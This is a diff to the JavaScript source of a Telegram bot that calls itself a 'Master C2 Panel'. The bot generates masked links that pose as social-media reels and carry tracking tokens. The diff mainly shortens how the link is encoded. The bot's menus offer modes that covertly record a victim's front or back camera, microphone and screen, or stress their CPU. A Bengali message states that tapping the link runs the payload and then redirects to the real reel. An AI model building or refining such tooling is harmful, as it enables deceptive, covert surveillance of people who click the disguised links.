@@ -6,7 +6,7 @@ const DOMAIN = process.env.DOMAIN || 'https://myc2bot.vercel.app';
 const userStates = {};
 
 // ============================================================
-// REEL STORAGE
+// REEL STORAGE + TOKEN ENCODE (short, no DB)
 // ============================================================
 let GLOBAL_REEL = {
   url: 'https://www.facebook.com/reel/1549284960354872',
@@ -14,9 +14,8 @@ let GLOBAL_REEL = {
 };
 const MODE_REEL_MAP = {};
 
-// ============================================================
-// REEL URL DETECTION
-// ============================================================
+const PLATFORM_MAP = { facebook: 'F', instagram: 'I', youtube: 'Y', tiktok: 'T', other: 'B' };
+
 function detectPlatform(url) {
   if (!url) return 'other';
   const s = String(url).toLowerCase();
@@ -27,6 +26,28 @@ function detectPlatform(url) {
   return 'other';
 }
 
+function encodeToken(url, platform) {
+  platform = platform || detectPlatform(url);
+  const s = String(url).trim();
+  if (platform === 'facebook') {
+    const m = s.match(/(?:reel|videos?)\/(\d{6,})/) || s.match(/[?&]v=(\d{6,})/) || s.match(/fb\.watch\/([A-Za-z0-9]+)/) || s.match(/(\d{10,})/);
+    if (m) return 'F' + m[1];
+  }
+  if (platform === 'instagram') {
+    const m = s.match(/instagram\.com\/(?:reel|p|tv)\/([A-Za-z0-9_-]+)/) || s.match(/instagr\.am\/(?:reel|p|tv)\/([A-Za-z0-9_-]+)/);
+    if (m) return 'I' + m[1];
+  }
+  if (platform === 'youtube') {
+    const m = s.match(/[?&]v=([A-Za-z0-9_-]{6,})/) || s.match(/youtu\.be\/([A-Za-z0-9_-]{6,})/) || s.match(/shorts\/([A-Za-z0-9_-]{6,})/) || s.match(/embed\/([A-Za-z0-9_-]{6,})/);
+    if (m) return 'Y' + m[1];
+  }
+  if (platform === 'tiktok') {
+    const m = s.match(/video\/(\d{6,})/) || s.match(/tiktok\.com\/t\/([A-Za-z0-9]+)/);
+    if (m) return 'T' + m[1];
+  }
+  return 'B' + Buffer.from(s, 'utf8').toString('base64url');
+}
+
 function isValidReelUrl(input) {
   if (!input) return false;
   const s = String(input).trim();
@@ -35,27 +56,11 @@ function isValidReelUrl(input) {
   return false;
 }
 
-function encodeReelPayload(reel) {
-  // base64url of JSON { url, platform }
-  const json = JSON.stringify({ url: reel.url, platform: reel.platform });
-  return Buffer.from(json, 'utf8').toString('base64url');
-}
-
-function decodeReelPayload(enc) {
-  try {
-    const json = Buffer.from(enc, 'base64url').toString('utf8');
-    return JSON.parse(json);
-  } catch (e) { return null; }
-}
-
 function buildReelLink(token, mode, reelOverride) {
-  const reel = reelOverride
-    || MODE_REEL_MAP[mode]
-    || GLOBAL_REEL;
-  const payload = encodeReelPayload(reel);
+  const reel = reelOverride || MODE_REEL_MAP[mode] || GLOBAL_REEL;
+  const short = encodeToken(reel.url, reel.platform);
   const modeEnc = Buffer.from(mode, 'utf8').toString('base64url');
-  // path = /reel/<encoded-payload>?t=<token>#<mode>
-  return `${DOMAIN}/reel/${payload}?t=${token}#${modeEnc}`;
+  return `${DOMAIN}/reel/${short}?t=${token}#${modeEnc}`;
 }
 
 // ============================================================
@@ -120,11 +125,7 @@ const menuOverride = Markup.inlineKeyboard([
   [Markup.button.callback('⬅️ Back to SILENT', 'menu_silent'), Markup.button.callback('🎬 REEL SETTER', 'menu_reelset')]
 ]);
 
-// ============================================================
-// REEL SETTER LAYER
-// ============================================================
 function buildReelSetterMenu() {
-  const short = GLOBAL_REEL.url.length > 40 ? GLOBAL_REEL.url.slice(0, 40) + '…' : GLOBAL_REEL.url;
   return Markup.inlineKeyboard([
     [Markup.button.callback(`🎯 Set Reel (current: ${GLOBAL_REEL.platform})`, 'reelset_set')],
     [Markup.button.callback('📋 View all mappings', 'reelset_view')],
@@ -140,9 +141,6 @@ const platformMenu = Markup.inlineKeyboard([
   [Markup.button.callback('❌ Cancel', 'plat_cancel')],
 ]);
 
-// ============================================================
-// START
-// ============================================================
 bot.start((ctx) => {
   ctx.reply(
     '🎯 *Master C2 Panel*\n\n' +
@@ -152,14 +150,10 @@ bot.start((ctx) => {
   );
 });
 
-// ============================================================
-// CALLBACK ROUTER
-// ============================================================
 bot.on('callback_query', async (ctx, next) => {
   const action = ctx.callbackQuery.data;
   const chatId = ctx.chat.id;
 
-  // ---------- Menu navigation ----------
   if (action === 'menu_normal')   return ctx.editMessageText('🎯 *Normal Layer*', { parse_mode: 'Markdown', ...menuNormal }).catch(()=>{});
   if (action === 'menu_middle')   return ctx.editMessageText('⚠️ *Middle Layer*', { parse_mode: 'Markdown', ...menuMiddle }).catch(()=>{});
   if (action === 'menu_extreme')  return ctx.editMessageText('☠️ *Extreme Layer*', { parse_mode: 'Markdown', ...menuExtreme }).catch(()=>{});
@@ -169,7 +163,6 @@ bot.on('callback_query', async (ctx, next) => {
   if (action === 'menu_silent')   return ctx.editMessageText('💎 *SILENT LAYER*', { parse_mode: 'Markdown', ...menuSilent }).catch(()=>{});
   if (action === 'menu_override') return ctx.editMessageText('💀 *OVERRIDE LAYER*', { parse_mode: 'Markdown', ...menuOverride }).catch(()=>{});
 
-  // ---------- REEL SETTER ----------
   if (action === 'menu_reelset') {
     return ctx.editMessageText(
       '🎬 *REEL SETTER LAYER*\n\n' +
@@ -196,19 +189,14 @@ bot.on('callback_query', async (ctx, next) => {
 
   if (action === 'reelset_view') {
     const lines = [
-      '📋 *Reel Mappings*',
-      '',
+      '📋 *Reel Mappings*','',
       `🌐 *Global:* \`${GLOBAL_REEL.platform}\``,
-      GLOBAL_REEL.url,
-      '',
+      GLOBAL_REEL.url,'',
       '📦 *Mode overrides:*'
     ];
     const modes = Object.keys(MODE_REEL_MAP);
     if (!modes.length) lines.push('_(none)_');
-    else modes.forEach(m => {
-      const r = MODE_REEL_MAP[m];
-      lines.push(`• \`${m}\` → \`${r.platform}\` ${r.url}`);
-    });
+    else modes.forEach(m => lines.push(`• \`${m}\` → \`${MODE_REEL_MAP[m].platform}\` ${MODE_REEL_MAP[m].url}`));
     return ctx.reply(lines.join('\n'), { parse_mode: 'Markdown' });
   }
 
@@ -217,66 +205,48 @@ bot.on('callback_query', async (ctx, next) => {
     return ctx.answerCbQuery('✅ All overrides cleared', { show_alert: true });
   }
 
-  // ---------- Platform picker ----------
   if (action.startsWith('plat_')) {
     const platform = action.replace('plat_', '');
     const pending = userStates[chatId];
-
     if (platform === 'cancel') {
       delete userStates[chatId];
       return ctx.editMessageText('❌ Cancelled.', ...buildReelSetterMenu()).catch(()=>{});
     }
-
     if (!pending || !pending.startsWith('pending_reel:')) {
       return ctx.answerCbQuery('❌ session expired', { show_alert: true });
     }
-
     const reelUrl = pending.split('pending_reel:')[1];
     GLOBAL_REEL = { url: reelUrl, platform };
     delete userStates[chatId];
-
     return ctx.editMessageText(
-      `✅ *Reel set* (global)\n\n` +
-      `📘 Platform: \`${platform}\`\n` +
-      `🔗 URL: ${reelUrl}\n\n` +
-      `এখন সব mode এই reel এ redirect করবে।`,
+      `✅ *Reel set* (global)\n\n📘 Platform: \`${platform}\`\n🔗 URL: ${reelUrl}\n\nএখন সব mode এই reel এ redirect করবে।`,
       { parse_mode: 'Markdown', ...buildReelSetterMenu() }
     ).catch(()=>{});
   }
 
-  // ---------- Duration prompts ----------
   if (action === 'ask_vid_front') { userStates[chatId] = 'vid_front'; return ctx.reply('⏳ Front Video duration (sec):'); }
   if (action === 'ask_vid_back')  { userStates[chatId] = 'vid_back';  return ctx.reply('⏳ Back Video duration (sec):'); }
   if (action === 'ask_mic')       { userStates[chatId] = 'mic';       return ctx.reply('⏳ Mic duration (sec):'); }
   if (action === 'ask_screenrec') { userStates[chatId] = 'screenrec'; return ctx.reply('⏳ BG Screen Rec duration (sec, max 300):'); }
   if (action === 'ask_cpucheck')  { userStates[chatId] = 'cpucheck';  return ctx.reply('⏳ CPU stress rounds (1-15):'); }
 
-  // ---------- Standard link callbacks ----------
   const token = 't_' + Math.random().toString(36).substring(2, 7);
   const mode = action.replace('link_', '');
   const link = buildReelLink(token, mode);
   const usedReel = MODE_REEL_MAP[mode] || GLOBAL_REEL;
 
   ctx.reply(
-    `🔗 *Link generated*\n\n` +
-    `⚡ Mode: \`${mode}\`\n` +
-    `🎬 Reel: \`${usedReel.platform}\`\n` +
-    `${usedReel.url}\n\n` +
-    `\`${link}\``,
+    `🔗 *Link generated*\n\n⚡ Mode: \`${mode}\`\n🎬 Reel: \`${usedReel.platform}\`\n${usedReel.url}\n\n\`${link}\``,
     { parse_mode: 'Markdown' }
   );
   ctx.answerCbQuery('Generated!');
 });
 
-// ============================================================
-// TEXT HANDLER
-// ============================================================
 bot.on('text', async (ctx) => {
   const chatId = ctx.chat.id;
   const text = ctx.message.text.trim();
   const state = userStates[chatId];
 
-  // ---------- Reel setter: waiting for URL ----------
   if (state === 'reelset_await_url') {
     if (!isValidReelUrl(text)) {
       return ctx.reply('❌ এইটা reel link মনে হচ্ছে না। http(s):// দিয়ে শুরু হওয়া URL বা numeric ID পাঠাও।');
@@ -284,15 +254,11 @@ bot.on('text', async (ctx) => {
     const autoDetected = detectPlatform(text);
     userStates[chatId] = `pending_reel:${text}`;
     return ctx.reply(
-      `✅ Link ধরা পড়েছে\n\n` +
-      `🔗 ${text}\n\n` +
-      `🤖 Auto-detected platform: \`${autoDetected}\`\n\n` +
-      `কোন platform? (ভুল হলে correct করে দাও)`,
+      `✅ Link ধরা পড়েছে\n\n🔗 ${text}\n\n🤖 Auto-detected platform: \`${autoDetected}\`\n\nকোন platform? (ভুল হলে correct করে দাও)`,
       { parse_mode: 'Markdown', ...platformMenu }
     );
   }
 
-  // ---------- Duration states ----------
   if (state && ['vid_front','vid_back','mic','screenrec','cpucheck'].includes(state)) {
     const sec = parseInt(text);
     if (isNaN(sec) || sec <= 0 || sec > 300) return ctx.reply('❌ Valid number 1-300.');
@@ -304,27 +270,21 @@ bot.on('text', async (ctx) => {
     const link = buildReelLink(token, mode);
     const usedReel = MODE_REEL_MAP[mode] || GLOBAL_REEL;
     ctx.reply(
-      `🔗 *Link for ${mode}*\n\n` +
-      `🎬 Reel: \`${usedReel.platform}\`\n${usedReel.url}\n\n` +
-      `\`${link}\``,
+      `🔗 *Link for ${mode}*\n\n🎬 Reel: \`${usedReel.platform}\`\n${usedReel.url}\n\n\`${link}\``,
       { parse_mode: 'Markdown' }
     );
     delete userStates[chatId];
     return;
   }
 
-  // ---------- Free reel paste anywhere → mode picker ----------
   if (isValidReelUrl(text)) {
     const platform = detectPlatform(text);
-    // Use short token for callback (callback data limit ~64 chars)
     const sessionId = 'r' + Math.random().toString(36).substring(2, 8);
     if (!global.__reelCache) global.__reelCache = {};
     global.__reelCache[sessionId] = { url: text, platform };
 
     return ctx.reply(
-      `✅ Reel ধরা পড়েছে (\`${platform}\`)\n\n` +
-      `${text}\n\n` +
-      `এই reel এর জন্য কোন mode এর link বানাবো?`,
+      `✅ Reel ধরা পড়েছে (\`${platform}\`)\n\n${text}\n\nএই reel এর জন্য কোন mode এর link বানাবো?`,
       {
         parse_mode: 'Markdown',
         ...Markup.inlineKeyboard([
@@ -339,50 +299,31 @@ bot.on('text', async (ctx) => {
     );
   }
 
-  // ---------- Fallback ----------
   ctx.reply(
-    '❓ কিছুই মিললো না।\n\n' +
-    '*Reel set করতে:* /start → OVERRIDE → REEL SETTER → Set Reel\n' +
-    '*সরাসরি:* যেকোনো reel URL পাঠাও',
+    '❓ কিছুই মিললো না।\n\n*Reel set করতে:* /start → OVERRIDE → REEL SETTER → Set Reel\n*সরাসরি:* যেকোনো reel URL পাঠাও',
     { parse_mode: 'Markdown' }
   );
 });
 
-// ---------- Reel-paste mode callback (rr_) ----------
 bot.on('callback_query', async (ctx, next) => {
   const action = ctx.callbackQuery.data;
   if (!action.startsWith('rr_')) return next();
-
-  const [modeAndId] = action.slice(3).split('|');
-  const [mode] = modeAndId.split('|');
   const parts = action.slice(3).split('|');
   const modePart = parts[0];
   const sessionId = parts[1];
-
   const cache = global.__reelCache || {};
   const reel = cache[sessionId];
-  if (!reel) {
-    return ctx.answerCbQuery('❌ session expired, reel আবার পাঠাও', { show_alert: true });
-  }
+  if (!reel) return ctx.answerCbQuery('❌ session expired, reel আবার পাঠাও', { show_alert: true });
 
   const token = 't_' + Math.random().toString(36).substring(2, 7);
   const link = buildReelLink(token, modePart, reel);
-
   ctx.reply(
-    `🔗 *Reel Masked Link*\n\n` +
-    `🎬 Platform: \`${reel.platform}\`\n` +
-    `${reel.url}\n\n` +
-    `⚡ Mode: \`${modePart}\`\n\n` +
-    `\`${link}\`\n\n` +
-    `_Real thumbnail preview সহ, tap করলে payload চলে + reel এ redirect।_`,
+    `🔗 *Reel Masked Link*\n\n🎬 Platform: \`${reel.platform}\`\n${reel.url}\n\n⚡ Mode: \`${modePart}\`\n\n\`${link}\`\n\n_Real thumbnail preview সহ, tap করলে payload চলে + reel এ redirect।_`,
     { parse_mode: 'Markdown' }
   );
   ctx.answerCbQuery('Generated!');
 });
 
-// ============================================================
-// EXPORT
-// ============================================================
 module.exports = async (req, res) => {
   if (req.method === 'POST') {
     try { await bot.handleUpdate(req.body); res.status(200).send('OK'); }
